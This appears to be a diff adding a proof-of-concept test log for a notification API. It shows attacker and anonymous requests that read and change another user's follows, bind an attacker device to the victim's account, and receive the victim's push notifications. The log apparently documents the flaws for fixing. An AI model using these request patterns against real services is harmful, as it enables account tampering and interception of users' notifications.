@@ -1,0 +1,30 @@
+Firebase Admin initialized
+[reel] ffmpeg binary: ffmpeg
+== control: no token ==
+GET /notifications/subscriptions (no auth): status=401 body={"error":"Unauthorized","message":"Authentication token required"}
+== A1: attacker token reads victim team follows ==
+GET /notifications/subscriptions?user_id=VICTIM: status=200 body={"get":"notifications/subscriptions","parameters":{"user_id":"22222222-2222-4222-8222-222222222222"},"results":1,"response":[{"user_id":"22222222-2222-4222-8222-222222222222","team_id":"127","created_at":"2026-01-01T00:00:00Z"}]}
+supabase call: {"kind":"supabase","table":"user_followed_teams","chain":[{"m":"select","args":["*"]},{"m":"eq","args":["user_id","22222222-2222-4222-8222-222222222222"]},{"m":"order","args":["created_at",{"ascending":false}]}]}
+== A2: attacker token adds follow to victim ==
+POST /notifications/subscribe: status=201 body={"message":"Subscription created successfully","response":{"user_id":"22222222-2222-4222-8222-222222222222","team_id":"999","created_at":"2026-12-03T03:17:39.167Z"}}
+supabase call: {"kind":"supabase","table":"user_followed_teams","chain":[{"m":"upsert","args":[{"user_id":"22222222-2222-4222-8222-222222222222","team_id":"999","created_at":"2026-12-03T03:17:39.167Z"},{"onConflict":["user_id","team_id"]}]},{"m":"select","args":[]},{"m":"single","args":[]}]}
+== A3: attacker token deletes victim follow ==
+DELETE /notifications/subscribe: status=200 body={"message":"Subscription removed successfully"}
+supabase call: {"kind":"supabase","table":"user_followed_teams","chain":[{"m":"delete","args":[]},{"m":"eq","args":["user_id","22222222-2222-4222-8222-222222222222"]},{"m":"eq","args":["team_id","127"]}]}
+victim follows now: [{"user_id":"22222222-2222-4222-8222-222222222222","team_id":"999","created_at":"2026-12-03T03:17:39.167Z"}]
+== sibling: match-subscribe ignores body user_id ==
+POST /notifications/match-subscribe: status=201 body={"message":"Match subscription created successfully","response":null}
+supabase call: {"kind":"supabase","table":"user_match_subscriptions","chain":[{"m":"upsert","args":[{"user_id":"11111111-1111-4111-8111-111111111111","fixture_id":42,"created_at":"2026-12-03T03:17:39.168Z"},{"onConflict":["user_id","fixture_id"]}]},{"m":"select","args":[]},{"m":"single","args":[]}]}
+== B1: anonymous binds attacker device to victim user_id ==
+Registered token for user 22222222-2222-4222-8222-222222222222
+POST /register-fcm-token (no auth): status=201 body={"message":"Token registered successfully"}
+victim token rows now: [{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"victim-device-token","device_type":"android"},{"user_id":"22222222-2222-4222-8222-222222222222","fcm_token":"attacker-device-token","device_type":"android","created_at":"2026-12-03T03:17:39.168Z"}]
+== B2: admin targets victim with /send-bulk; tokens actually sent ==
+Bulk notification to 1 users
+[audience] notif_audience_page missing — using table fallback (run the v2 migration)
+Notification complete: Success=1, Failure=0, Invalid=0
+POST /send-bulk user_ids=[VICTIM]: status=200 body={"success_count":1,"failure_count":0,"message":"Sent to 1 devices","invalid_tokens":[]}
+fcm sends: [{"m":"sendEachForMulticast","tokens":["victim-device-token","attacker-device-token"]}]
+== C1: anonymous heartbeat for victim user_id ==
+POST /app/heartbeat (no auth): status=200 body={"ok":true}
+rpc call: {"kind":"supabase","table":"rpc:notif_touch_activity","chain":[{"m":"rpc","args":[{"p_user_id":"22222222-2222-4222-8222-222222222222","p_platform":null,"p_app_version":null,"p_fcm_token":null}]}]}
